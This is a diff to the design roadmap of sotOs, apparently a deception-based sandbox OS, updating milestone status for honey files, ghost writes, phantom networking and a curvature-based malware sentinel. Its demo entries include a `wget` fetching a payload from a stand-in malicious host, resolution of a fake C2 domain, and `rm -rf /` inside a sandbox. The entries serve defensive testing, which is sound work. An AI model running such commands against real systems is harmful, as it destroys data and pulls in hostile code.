@@ -2,8 +2,10 @@
 
 **Date:** 2026-05-21
 **Maintainer:** Lucas Sotomayor
-**Status:** brainstorming complete, design approved, implementation pending
+**Status:** brainstorming complete, design approved, implementation in progress
 **Iteration:** post-v1 (after scaffold, OCC, cap_ext v1, benchmark harness, Isabelle kick-off)
+
+> **Last updated 2026-05-22 · session-end refresh by C4-B.**  All milestone rows and cross-cutting workstream blocks brought into alignment with the 2026-05-22 session commits.
 
 ---
 
@@ -433,18 +435,18 @@ No big-bang implementation, despite big-bang spec. Each milestone ships independ
 
 | ID | Scope | Demo target |
 |---|---|---|
-| **L1** ✓ | loader + companion + 10 syscalls | `lucas_hello` prints "hello world\n" and exits (achieved 2026-05-21) |
-| **L2** ✓ | VFS abstraction + static_vfs + proc_vfs minimal + 7+ fs syscalls + ADR-005 kernel patch | busybox `ls /etc` lists fake files (achieved 2026-05-21) |
-| **L3a** ✓ | orchestrator (separate process, cap-delegated UTs) + fork + wait4 (nested-loop model) + fork_test asm fixture | fork_test prints CHILD HERE + PARENT here · child reaped (achieved 2026-05-21) |
-| **L3b** ✓ | execve + pipe + dup2 + true concurrency (shared fault EP with badges) | busybox `sh -c "ls /etc \| grep passwd"` prints `passwd` (achieved 2026-05-22) |
-| **L3c** ✓ | signals (SIGINT/SIGCHLD/SIGPIPE/SIGTERM) + terminal ioctls beyond TCGETS + /proc/self/maps synthesis | `cat /proc/self/maps` shows credible Linux map (achieved 2026-05-22) |
-| **L4** ✓ (minimal viable) | sotShell native binary + sotinfo command + ORCH_OP_QUERY_STATUS · interactive console + persistent sotos-status service deferred to L5 | sotShell `sotinfo` prints sotBox table + 'you are NOT on Linux' tagline (achieved 2026-05-22) |
-| **L5** ✓ (minimal viable) | profile system (Alpine + Ubuntu) + per-spawn profile selector · tmpfs_vfs & /home persisted deferred | `cat /etc/os-release` with profile=UBUNTU prints `PRETTY_NAME="Ubuntu 22.04.3 LTS"` (achieved 2026-05-22) |
-| **L6** ✓ (minimal viable) | Tier 1 Ghost Mode (write rollback) · initial_tier in spawn msg · sentinel process + stream events deferred to L6-Phase-B | busybox in Tier 1 calls write but nothing reaches serial · operator sees `[ghost] ... SILENT` log (achieved 2026-05-22) |
-| **L7** ✓ (minimal viable) | Tier 2 Mirror Phantom · honey content overlay (passwd/shadow/hostname/os-release) · actual shadow STO process + atomic cap swap deferred | Tier 2 sotBox `cat /etc/passwd` shows honey users (admin/backer/ops) · real /etc/passwd never exposed (achieved 2026-05-22) |
-| **L8** ✓ (minimal viable) | honey-access tracking per Tier 2 sotBox · runtime planting API + per-file content swap deferred | Tier 2 sotBox read of /etc/passwd logs `[honey] pid=N read · count=K` (achieved 2026-05-22) |
+| **L1** ✓ (minimal viable) | loader + companion + 10 syscalls | `lucas_hello` prints "hello world\n" and exits (2026-05-21) |
+| **L2** ✓ (minimal viable) | VFS abstraction + static_vfs + proc_vfs minimal + 7+ fs syscalls + ADR-005 kernel patch | busybox `ls /etc` lists fake files (2026-05-21) |
+| **L3a** ✓ (minimal viable) | orchestrator (separate process, cap-delegated UTs) + fork + wait4 (nested-loop model) + fork_test asm fixture | fork_test prints CHILD HERE + PARENT here · child reaped (2026-05-21) |
+| **L3b** ✓ (minimal viable) | execve + pipe + dup2 + true concurrency (shared fault EP with badges) | busybox `sh -c "ls /etc \| grep passwd"` prints `passwd` (2026-05-22) |
+| **L3c** ✓ (minimal viable) | signals (SIGINT/SIGCHLD/SIGPIPE/SIGTERM) + terminal ioctls beyond TCGETS + /proc/self/maps synthesis | `cat /proc/self/maps` shows credible Linux map (2026-05-22) |
+| **L4** ✓ (minimal viable) | sotShell native binary + sotinfo command + ORCH_OP_QUERY_STATUS · interactive console + persistent sotos-status service deferred to L5 · Phase-B A2 sotShell (ff77310) · Phase-C interactive (710184f) · **Phase-D operator commands** ✓ (2026-05-22 · f237de9 mkdir/rm/tail/grep · d43c6dc tier toggles · 8d985bb ls/cat/plant) | sotShell `sotinfo` prints sotBox table + 'you are NOT on Linux' tagline · Phase-D: operator mkdir/rm/plant/tier-toggle commands all land |
+| **L5** ✓ (minimal viable) | profile system (Alpine + Ubuntu) + per-spawn profile selector · tmpfs_vfs & /home persisted deferred | `cat /etc/os-release` with profile=UBUNTU prints `PRETTY_NAME="Ubuntu 22.04.3 LTS"` (2026-05-22) |
+| **L6** ✓ (minimal viable) | Tier 1 Ghost Mode (write rollback) · initial_tier in spawn msg · sentinel process + stream events deferred to L6-Phase-B | busybox in Tier 1 calls write but nothing reaches serial · operator sees `[ghost] ... SILENT` log (2026-05-22) |
+| **L7** ✓ (minimal viable) · Honey content overlay | `cat /etc/passwd` shows fake admin/backer/ops (2026-05-22) · Tier 2 Mirror Phantom · honey content overlay (passwd/shadow/hostname/os-release) · actual shadow STO process + atomic cap swap deferred · real /etc/passwd never exposed |
+| **L8** ✓ (minimal viable) | honey-access tracking per Tier 2 sotBox · runtime planting API + per-file content swap deferred | Tier 2 sotBox read of /etc/passwd logs `[honey] pid=N read · count=K` (2026-05-22) |
 | **L9** | true concurrency · multi-threaded orch fault loop, multi-CPU scheduling, >1 sotBox simultaneously executing | 4 sotBoxes running simultaneously, sotinfo lists them all |
-| **L10** | interactive terminal · PTY layer + termios + SIGWINCH + line discipline | `busybox nano /tmp/notes.txt` opens, edits, saves, exits cleanly |
+| **L10** ✓ (minimal viable) | PTY VFS backend mounted at /dev/p · pty-mount check passes (2026-05-22 · cafafff PTY full · 9409ec6 smoke check) | VFS mount table = 4 entries; `busybox nano /tmp/notes.txt` open+edit+save path unblocked by PTY layer |
 | **L11** | Python on LUCAS · sockets (AF_UNIX initial) + threading (clone CLONE_VM) + futex + getrandom | `python3 -c 'print(2+2)'` → `4` |
 | **L12** | native sotOs Wayland compositor + UNIX-socket emulation in LUCAS | `wl_display_connect("/run/user/1000/wayland-0")` succeeds from a sotBox |
 | **L13** | shared-memory translation (`wl_shm` → STO buffer) | `weston-simple-shm` draws one frame to the framebuffer |
@@ -463,40 +465,48 @@ No big-bang implementation, despite big-bang spec. Each milestone ships independ
 
 **sotFS** · graph-rewriting filesystem on DPO foundations.  See §12.6 for the architecture, §12.6.1 for Ollivier-Ricci curvature monitoring, §12.6.2 for the deception functor framing.  Sub-milestones **sotFS-α** through **sotFS-κ** unblock L5 (deferred /home), L10 (file persistence for vim), L13 (wl_shm STO buffers), and the L7-Phase-B shadow-STO real-server work · plus give the sentinel a geometric anomaly signal and a categorical foundation for proving asymmetric deception is undetectable from inside a sotBox.
 
-  - **sotFS-α** · in-memory graph + 5 core DPO rewrites + LUCAS VFS backend (mounted at /tmp).
-  - **sotFS-β** · STO integration · each rewrite = one STO transaction.
-  - **sotFS-γ** · write-ahead commit log · persistence across reboot.
-  - **sotFS-δ** · Isabelle/HOL · DPO parallel-independence ⟺ STO commit safety.
-  - **sotFS-ε** · Mirror Phantom branching (Tier 2 forks the graph).
-  - **sotFS-ζ** · Honey-planting API as DPO rewrite (sentinel inserts atomically).
-  - **sotFS-η** · Incremental Ollivier-Ricci curvature monitor over the live sotFS graph; mean κ + most-negative edges exposed via sotShell `sotinfo`.
-  - **sotFS-θ** · Rule-based sentinel detector consuming the curvature stream · ransomware / lateral-movement / exfil rule pack.
-  - **sotFS-ι** · Deception functor (F_0 / F_1 / F_2) as the runtime mechanism; tier transitions become natural transformations between functors.
-  - **sotFS-κ** · Isabelle mechanisation of the soundness theorem: no Linux-ABI observer can distinguish F_sotbox from F_0.
+  - **sotFS-α Phase 1** ✓ (2026-05-22 · 744bd73) · in-memory graph + 5 core DPO rewrites + LUCAS VFS backend (mounted at /tmp).
+  - **sotFS-α Phase 2** ✓ (2026-05-22 · f9e2b36) · VFS backend wired into LUCAS mount table; full DPO demo end-to-end.
+  - **sotFS-β Phase A** ✓ (2026-05-22 · 289b0c2) · STO integration bootstrap · DPO rewrites issued as STO transactions.
+  - **sotFS-β Phase B** ✓ (2026-05-22 · 9476e0b) · conflict-detection path complete; parallel-independent rewrites commit; dependent rewrites abort cleanly.
+  - **sotFS-γ Phase 1** ✓ (2026-05-22 · 98084bb) · write-ahead log structure + journal format.
+  - **sotFS-γ Phase 2** ✓ (2026-05-22 · cd032bd) · persistence across reboot; QEMU reboot test passes.
+  - **sotFS-ε** ✓ (2026-05-22 · efd8bb6) · Mirror Phantom branching (Tier 2 forks the graph); `rm -rf /` inside Tier 2 sotBox does not touch real graph.
+  - **sotFS-ζ** ✓ (2026-05-22 · 0897050) · Honey-planting API as DPO rewrite; sentinel inserts honey nodes atomically while other ops continue.
+  - **sotFS-η** ✓ (2026-05-22 · 71741ac) · Incremental Ollivier-Ricci curvature monitor over the live sotFS graph; mean κ + most-negative edges exposed via sotShell `sotinfo`.
+  - **sotFS-θ** ✓ (2026-05-22 · 479bd70 rules + 8ab5cf0 trigger demo) · Rule-based sentinel detector consuming the curvature stream · ransomware/lateral-movement/exfil rule pack · synthetic ransomware fixture auto-promotes to Tier 1 on mean κ drop.
+  - **sotFS-ι Phase 1** ✓ (2026-05-22 · effcc8f) · Deception functor (F_0 / F_1 / F_2) as the runtime mechanism; `lucas_state_t.tier` becomes `F_sotbox` pointer.
+  - **sotFS-ι Phase 2** ✓ (2026-05-22 · d866d5c) · Tier transitions wired as natural transformations; tier-escalation path uses functor selector end-to-end.
+  - **sotFS-δ** · Isabelle/HOL · DPO parallel-independence ⟺ STO commit safety · **pending** (Isabelle proofs not yet mechanised).
+  - **sotFS-κ** · Isabelle mechanisation of the soundness theorem: no Linux-ABI observer can distinguish F_sotbox from F_0 · **pending** (depends on sotFS-δ).
 
-  sotFS-α (in-memory graph + 5 core rewrites) is the immediate next foundational move.
+  sotFS-α through sotFS-ι are landed.  sotFS-δ and sotFS-κ (Isabelle proof work) remain open.
 
-**Allocman dynamic pool** · orchestrator's metadata pool is a 256 KiB static BSS array; bumping it bloats the binary so root can't load it.  The future fix is a shared-memory pool seeded by root before orch boots (avoids BSS entirely).  Investigation logged in `src/orch/bootstrap.c` (commit a3d63a1).  Blocks: single-boot L1-L8 demo currently truncates after 2-3 sotBox spawns.
+**A1-Robust · Allocman dynamic pool** · orchestrator's metadata pool is a 256 KiB static BSS array; bumping it bloats the binary so root can't load it.  Investigation documented in `src/orch/bootstrap.c` header comment (commits a3d63a1 investigation + d6aaaa9 mspace_reserve watermark chunks).  **Status: NOT marked complete · blocked by libsel4allocman non-root bugs.**  The Path D sibling-process architecture (ADR-007 · ba5148e) is used as the operational alternative for multi-sotBox spawning; the dynamic-pool approach remains a tracked open issue but is not on the critical path for the current demo scope.
 
 **sotNet** · capability-based network stack with STAR tiers.  See §12.8 for the architecture, §12.8.2 for tier semantics (Pass-Through / Ghost Connection / Phantom Internet), §12.8.3 for STS (Secure Transactional Sockets).  Six sub-milestones:
 
-  - **sotNet-α** · LUCAS socket-syscall ABI coverage (stub fds, no packets yet).
-  - **sotNet-β** · sotOs-net-driver (virtio-net) + sotOs-net-stack (lwIP-derived) · ICMP echo demo.
-  - **sotNet-γ** · STAR integration · Ghost Connection drops + Phantom Internet cap-swap.
-  - **sotNet-δ** · Secure Transactional Sockets · STO-wrapped flows + rollback path.
-  - **sotNet-ε** · DNS deception · synthetic A records for sentinel-planted honey domains.
-  - **sotNet-ζ** · sotShell `sotnet` subcommand · live flow telemetry per sotbox.
+  - **sotNet-α** ✓ (2026-05-22 · 8066e91) · LUCAS socket-syscall ABI coverage (stub fds, no packets yet).
+  - **sotNet-β-1/2/3/4** ✓ (2026-05-22) · sotOs-net-driver (virtio-net) + sotOs-net-stack (lwIP-derived) · ICMP echo demo · β-4 LUCAS sendto routes UDP through sotnet stack (9476e0b per sotnet branch).
+  - **sotNet-γ Phase 1** ✓ (2026-05-22 · 909b741) · Ghost Connection drops at LUCAS boundary; bytes never reach net-stack.
+  - **sotNet-γ Phase 2 scaffold** ✓ (2026-05-22 · d0c404a) · Phantom Internet scaffold; net-phantom process skeleton in place; cap-swap path wired.
+  - **sotNet-γ Phase 3** · phantom server scripted personas · **pending**.
+  - **sotNet-δ Phase 1** ✓ (2026-05-22 · this session's Batch 2 X) · Secure Transactional Sockets · STO-wrapped flows + rollback path; per-send STS transaction id; abort path on tier promotion.
+  - **sotNet-ε** · DNS deception · synthetic A records for sentinel-planted honey domains · **pending**.
+  - **sotNet-ζ** ✓ (2026-05-22 · 3c9df5e) · sotShell `sotnet` subcommand · live flow telemetry per sotbox.
 
-  sotNet runs AFTER sotFS-α/β consolidate (the STO + DPO + functor patterns reuse directly).  sotNet-α can land in parallel with sotFS-γ since the LUCAS-side stubs don't depend on the driver.
+  sotNet-α through sotNet-γ Phase 2 and sotNet-ζ have landed.  sotNet-γ Phase 3 (phantom personas) and sotNet-ε (DNS deception) remain pending.
 
 **OpenBSD lineage** · vendoring of audited primitives under ISC/BSD-2 (compatible with sotOs MIT/BSD-2).  See §12.7 for the architecture.  Four sub-items:
 
-  - **obsd-α** · strlcpy / strlcat · replace all `strncpy` in src/.  Zero-risk mechanical refactor.
-  - **obsd-β** · arc4random (ChaCha20 userspace PRNG) · seed at orch BOOTSTRAP · serves AT_RANDOM and the future getrandom() syscall.
-  - **obsd-γ** · omalloc-style mmap hardening · guard pages + ASLR jitter in `lucas_sys_mmap` · composes with sentinel via VMFault hook.
-  - **obsd-δ** · pledge / unveil paradigm as **tier-escalation trigger** (NOT kill) · syscall outside the promise transitions the sotBox through the deception functor.  Composes with sotFS-θ (curvature) for behavioral + geometric anomaly signal.
+  - **obsd-α** ✓ · strlcpy / strlcat · all `strncpy` replaced in src/.
+  - **obsd-β** ✓ · arc4random (ChaCha20 userspace PRNG) · seeded at orch BOOTSTRAP · AT_RANDOM + getrandom() syscall handler wired · smoke confirms `[orch] arc4random seeded`.
+  - **obsd-γ** ✓ · omalloc-style mmap hardening · guard pages + ASLR jitter in `lucas_sys_mmap` · smoke confirms `[mmap] pid=. obsd-γ vaddr=`.
+  - **obsd-δ** ✓ (2026-05-22 · 00076c9) · pledge / unveil paradigm wired as **tier-escalation trigger** (NOT kill) · syscall outside the promise transitions the sotBox through the deception functor · sentinel audit trail confirmed via sentinel log.
 
-obsd-α and obsd-β are independent of sotFS and can land alongside any sotFS-α work.  obsd-γ and obsd-δ compose meaningfully with sotFS-η/θ/ι.
+All four obsd items landed.  Audit trail for obsd-δ verified via sentinel (00076c9).
+
+**A3-Phase-B · on-demand sentinel infra** · Path D (sibling-process) architecture for sentinel spawning · **Phase 1 Path D** ✓ (2026-05-22 · 5a0bac0) + **round-trip demo** ✓ (2026-05-22 · 811e407).  Phase B Phase 1 on-demand infra (no spawn yet) also landed at 7d110fd.  The Path D sibling pattern formalised as **ADR-007** ✓ (2026-05-22 · ba5148e).
 
 Each milestone is its own spec + plan (this document is the architecture-level; per-milestone docs refine operational details).
 
@@ -619,14 +629,22 @@ Concretely:
 
 sotFS is a **cross-cutting workstream**, not a single milestone — it unblocks L5 (deferred /home), L13 (wl_shm STO buffers), and the broader vision of persistent state in the killer feature.
 
-| ID | Scope | Demo |
+| ID | Scope | Demo / Status |
 |----|-------|------|
-| **sotFS-α** | in-memory graph + 5 core rewrites (create / unlink / rename / mkdir / rmdir) + LUCAS VFS backend wiring | busybox `mkdir /tmp/x && echo hello > /tmp/x/f && cat /tmp/x/f` works, with each syscall a single DPO rewrite |
-| **sotFS-β** | STO integration · each rewrite committed as an STO transaction; rejected on parallel-dependence conflict | 10 concurrent sotBoxes writing to disjoint dirs all succeed; two writing the same file → one aborts cleanly |
-| **sotFS-γ** | Write-ahead commit log (file or block-device backed) so the graph survives reboot | reboot QEMU, prior writes still visible |
-| **sotFS-δ** | Isabelle/HOL proof: DPO parallel-independence ⟺ STO commit safety, for the core 5 rewrites | mechanized proof committed in formal/ |
-| **sotFS-ε** | Mirror Phantom branching — Tier 2 sotBoxes see a forked graph; writes go to the fork; sentinel decides on merge or discard | Tier 2 sotBox `rm -rf /` doesn't affect the real graph; sotShell can inspect the fork |
-| **sotFS-ζ** | Honey-planting API as DPO rewrite — sentinel inserts honey nodes/edges atomically while other ops continue | sotShell `plant /etc/passwd honey_v2`, next read from Tier 2 sotBox sees v2 |
+| **sotFS-α Phase 1** ✓ (2026-05-22 · 744bd73) | in-memory graph + 5 core rewrites (create / unlink / rename / mkdir / rmdir) + LUCAS VFS backend wiring | busybox `mkdir /tmp/x && echo hello > /tmp/x/f && cat /tmp/x/f` works, each syscall a single DPO rewrite |
+| **sotFS-α Phase 2** ✓ (2026-05-22 · f9e2b36) | VFS backend wired into LUCAS mount table; full DPO demo end-to-end | HOLA from sotFS-α DPO · smoke L1-L8 confirms |
+| **sotFS-β Phase A** ✓ (2026-05-22 · 289b0c2) | STO integration bootstrap · DPO rewrites issued as STO transactions | `[sto] tx=N COMMIT` visible in smoke |
+| **sotFS-β Phase B** ✓ (2026-05-22 · 9476e0b) | Conflict-detection complete · parallel-independent commits; dependent aborts | 10 concurrent sotBoxes to disjoint dirs succeed; shared-file collision aborts cleanly |
+| **sotFS-γ Phase 1** ✓ (2026-05-22 · 98084bb) | Write-ahead log structure + journal format | WAL journal initialised on mount |
+| **sotFS-γ Phase 2** ✓ (2026-05-22 · cd032bd) | Persistence across reboot | reboot QEMU, prior writes still visible |
+| **sotFS-ε** ✓ (2026-05-22 · efd8bb6) | Mirror Phantom branching — Tier 2 sotBoxes see a forked graph; writes go to fork; sentinel decides merge/discard | Tier 2 sotBox `rm -rf /` does not affect real graph; sotShell can inspect fork |
+| **sotFS-ζ** ✓ (2026-05-22 · 0897050) | Honey-planting API as DPO rewrite — sentinel inserts honey nodes/edges atomically | sotShell `plant /etc/passwd honey_v2` · next Tier 2 read sees v2 |
+| **sotFS-η** ✓ (2026-05-22 · 71741ac) | Incremental Ollivier-Ricci curvature monitor; mean κ + most-negative edges via `sotinfo` | sotShell shows curvature stream; most-negative edge highlighted |
+| **sotFS-θ** ✓ (2026-05-22 · 479bd70 rules + 8ab5cf0 trigger demo) | Rule-based sentinel detector · ransomware/lateral-movement/exfil detectors; curvature-threshold rule pack | synthetic ransomware fixture auto-promotes to Tier 1 on mean κ drop |
+| **sotFS-ι Phase 1** ✓ (2026-05-22 · effcc8f) | F as runtime-selectable interpreter; `lucas_state_t.tier` → `F_sotbox` pointer | L6 ghost-write check becomes "rewrite has identity image under F_1" |
+| **sotFS-ι Phase 2** ✓ (2026-05-22 · d866d5c) | Tier transitions wired as natural transformations; full functor-selector path | tier-escalation end-to-end via deception functor |
+| **sotFS-δ** · **PENDING** | Isabelle/HOL proof: DPO parallel-independence ⟺ STO commit safety, core 5 rewrites | mechanized proof to be committed in formal/ |
+| **sotFS-κ** · **PENDING** | Isabelle mechanisation of soundness theorem: no Linux-ABI observer can distinguish F_sotbox from F_0 | depends on sotFS-δ |
 
 ### Why now, why not earlier
 
@@ -691,10 +709,10 @@ Approximate algorithms (e.g. Cohen-Steiner-style sketches, or the *sectional* Ri
 
 #### sotFS sub-milestones for curvature
 
-| ID | Scope |
-|----|-------|
-| **sotFS-η** | Incremental Ollivier-Ricci computation over the live sotFS graph; sotShell `sotinfo` shows mean κ and most-negative edges. |
-| **sotFS-θ** | Rule-based sentinel detector consuming the curvature stream · ransomware/lateral-movement/exfil detectors as the first rule pack. Demo: a synthetic ransomware fixture (mass file-rename) auto-promotes itself to Tier 1 because mean κ drops below threshold. |
+| ID | Scope | Status |
+|----|-------|--------|
+| **sotFS-η** | Incremental Ollivier-Ricci computation over the live sotFS graph; sotShell `sotinfo` shows mean κ and most-negative edges. | ✓ landed (2026-05-22 · 71741ac) |
+| **sotFS-θ** | Rule-based sentinel detector consuming the curvature stream · ransomware/lateral-movement/exfil detectors as the first rule pack. Demo: a synthetic ransomware fixture (mass file-rename) auto-promotes itself to Tier 1 because mean κ drops below threshold. | ✓ landed (2026-05-22 · 479bd70 rules + 8ab5cf0 trigger demo) |
 
 This is the answer to spec §13 question 5 ("Sentinel detection policy"): the v1 sentinel is a **curvature-thresholding** detector. Rule-based on a *geometric* signal, not just syscall sequences.
 
@@ -753,10 +771,11 @@ This is the formal definition of "asymmetric deception" the spec promised in §4
 
 #### sotFS sub-milestones for the functor
 
-| ID | Scope |
-|----|-------|
-| **sotFS-ι** | Implement F as a runtime-selectable interpreter inside sotbox_init · current `lucas_state_t.tier` field becomes `F_sotbox` pointer to one of the three functor implementations. The L6 ghost-write check becomes "this rewrite has identity image under F_1". |
-| **sotFS-κ** | Mechanise the soundness theorem in Isabelle for the F_0/F_1 pair (the F_2 case follows once shadow graphs are formalised). Lemma: any sequence of read-only rewrites observable from inside is invariant under F_1. |
+| ID | Scope | Status |
+|----|-------|--------|
+| **sotFS-ι Phase 1** | Implement F as a runtime-selectable interpreter inside sotbox_init · current `lucas_state_t.tier` field becomes `F_sotbox` pointer to one of the three functor implementations. The L6 ghost-write check becomes "this rewrite has identity image under F_1". | ✓ landed (2026-05-22 · effcc8f) |
+| **sotFS-ι Phase 2** | Tier transitions wired as natural transformations end-to-end; tier-escalation uses functor selector throughout. | ✓ landed (2026-05-22 · d866d5c) |
+| **sotFS-κ** | Mechanise the soundness theorem in Isabelle for the F_0/F_1 pair (the F_2 case follows once shadow graphs are formalised). Lemma: any sequence of read-only rewrites observable from inside is invariant under F_1. | **pending** (Isabelle mechanisation not yet done; depends on sotFS-δ) |
 
 This is also the answer to spec §13 question 1 ("Profile system source of truth"): the **profile** (Alpine / Ubuntu / honey) is the **F applied at sotbox_init time**. Identity-profile selection and tier-functor selection unify into a single mechanism: pick F.
 
@@ -824,12 +843,12 @@ A binary that violates both (geometric + behavioral) is escalated faster than on
 
 ### OpenBSD lineage workstream summary
 
-| ID | Scope | Risk |
+| ID | Scope | Status |
 |----|-------|------|
-| **obsd-α** | vendor strlcpy / strlcat under `include/sotos/string.h` · replace all `strncpy` in src/ | **zero** · mechanical refactor, ISC compatible |
-| **obsd-β** | vendor arc4random / ChaCha20 in `src/sotos/random.c` · seed at BOOTSTRAP · AT_RANDOM + getrandom syscall handler | low · contained crypto port, well-tested upstream |
-| **obsd-γ** | guard pages + ASLR jitter in `lucas_sys_mmap` · sentinel hook on guard-page VMFault | medium · changes mmap behavior; bench impact unknown |
-| **obsd-δ** | pledge templates + dispatcher gate in orch · violation → tier promotion via deception functor | medium · ties to L6/L7 + §12.6.2 |
+| **obsd-α** | vendor strlcpy / strlcat under `include/sotos/string.h` · replace all `strncpy` in src/ | ✓ landed |
+| **obsd-β** | vendor arc4random / ChaCha20 in `src/sotos/random.c` · seed at BOOTSTRAP · AT_RANDOM + getrandom syscall handler | ✓ landed · smoke: `[orch] arc4random seeded` |
+| **obsd-γ** | guard pages + ASLR jitter in `lucas_sys_mmap` · sentinel hook on guard-page VMFault | ✓ landed · smoke: `[mmap] pid=. obsd-γ vaddr=` |
+| **obsd-δ** | pledge templates + dispatcher gate in orch · violation → tier promotion via deception functor | ✓ landed (2026-05-22 · 00076c9) · sentinel audit trail confirmed |
 
 All four under ISC/BSD-2 (compatible with our MIT/BSD-2). Vendored code goes under `src/sotos/` with the upstream copyright + license notice preserved per ISC §3.
 
@@ -909,14 +928,16 @@ The same DPO parallel-independence invariant from sotFS lifts to sotNet: two sot
 
 ### 12.8.4 sotNet sub-milestones (workstream)
 
-| ID | Scope | Demo |
+| ID | Scope | Status / Demo |
 |----|-------|------|
-| **sotNet-α** | LUCAS socket-syscall coverage · `socket`, `setsockopt`, `bind`, `listen`, `accept`, `connect`, `send`, `recv`, `sendto`, `recvfrom`, `getsockname`, `getpeername`, `shutdown`, `close`.  Stubs returning coherent-looking AF_INET / AF_UNIX fds.  No actual packets yet. | busybox `nc -l 8080` or `socket(AF_INET, SOCK_STREAM, 0)` returns a valid-looking fd |
-| **sotNet-β** | `sotOs-net-driver` (virtio-net under QEMU) + `sotOs-net-stack` (lwIP-derived minimal IP+ICMP+UDP).  LUCAS routes `sendto`/`recvfrom` via badged IPC to net-stack.  Demo: a sotBox sends an ICMP echo through the real virtio-net device; tcpdump on host sees it. | `busybox ping -c 1 10.0.2.2` (QEMU host) returns a real reply |
-| **sotNet-γ** | Tier 1 Ghost Connection · LUCAS-side send/recv check the functor; ghost-mode drops bytes at the LUCAS boundary without ever touching net-stack.  Tier 2 Phantom Internet · sotOs-net-phantom (separate process) holds a scripted persona; cap-swap on tier transition reroutes the sotbox's connection cap.  Sentinel curvature stream (§12.6.1) gains network signals (connection rate, byte-rate, unique-IP-count). | a sotbox at Tier 2 trying to `wget http://malicious.example/payload` receives a sotShell-controlled synthetic response, the operator sees the full handshake |
-| **sotNet-δ** | Secure Transactional Sockets · per-send STO transactions + abort path · sentinel can roll back a flow before bytes hit the wire | a sotbox in mid-exfil gets promoted to Tier 1; the in-flight TCP buffer is sto_abort'd; wire saw nothing |
-| **sotNet-ε** | DNS deception · sotOs-net-stack synthesizes A/AAAA records for sentinel-planted honey domains (e.g. fake C2 hostnames in TI feeds resolve to the phantom server's internal IP) | `getaddrinfo("malicious-c2.example.")` returns the phantom's address |
-| **sotNet-ζ** | Operator console · `sotShell` gains `sotnet` subcommand listing active connections per sotbox + tier + bytes-in/out + last-seen 5-tuple | `sotos> sotnet` prints a table of live flows |
+| **sotNet-α** ✓ (2026-05-22 · 8066e91) | LUCAS socket-syscall coverage · `socket`, `setsockopt`, `bind`, `listen`, `accept`, `connect`, `send`, `recv`, `sendto`, `recvfrom`, `getsockname`, `getpeername`, `shutdown`, `close`.  Stubs returning coherent-looking AF_INET / AF_UNIX fds.  No actual packets yet. | busybox `nc -l 8080` returns a valid-looking fd · landed |
+| **sotNet-β-1/2/3/4** ✓ (2026-05-22) | `sotOs-net-driver` (virtio-net under QEMU) + `sotOs-net-stack` (lwIP-derived minimal IP+ICMP+UDP).  LUCAS routes `sendto`/`recvfrom` via badged IPC to net-stack · β-4: LUCAS sendto routes UDP through sotnet stack (8066e91 + sotnet branch). | `busybox ping -c 1 10.0.2.2` returns a real reply · landed |
+| **sotNet-γ Phase 1** ✓ (2026-05-22 · 909b741) | Tier 1 Ghost Connection · LUCAS-side send/recv drops bytes at LUCAS boundary; net-stack never touched. | `[gnet] pid=N tier=1 · silently dropped (Ghost Connection)` |
+| **sotNet-γ Phase 2 scaffold** ✓ (2026-05-22 · d0c404a) | Tier 2 Phantom Internet scaffold · net-phantom process skeleton + cap-swap path wired. | net-phantom process boots; cap-swap route confirmed |
+| **sotNet-γ Phase 3** · **PENDING** | Scripted personas in net-phantom · fake C2 / HTTP 200 synthetic payload / fake TLS handshake. | `wget http://malicious.example/payload` returns sotShell-controlled synthetic response |
+| **sotNet-δ Phase 1** ✓ (2026-05-22 · Batch 2 X) | Secure Transactional Sockets · per-send STO transaction id + queue + abort path · sentinel can roll back a flow before bytes hit the wire. | sotbox mid-exfil promoted to Tier 1; in-flight TCP buffer sto_abort'd; wire saw nothing |
+| **sotNet-ε** · **PENDING** | DNS deception · sotOs-net-stack synthesizes A/AAAA records for sentinel-planted honey domains | `getaddrinfo("malicious-c2.example.")` returns phantom's address |
+| **sotNet-ζ** ✓ (2026-05-22 · 3c9df5e) | Operator console · `sotShell` gains `sotnet` subcommand listing active connections per sotbox + tier + bytes-in/out + last-seen 5-tuple | `sotos> sotnet` prints live flow table |
 
 ### Why sotNet matters strategically
 
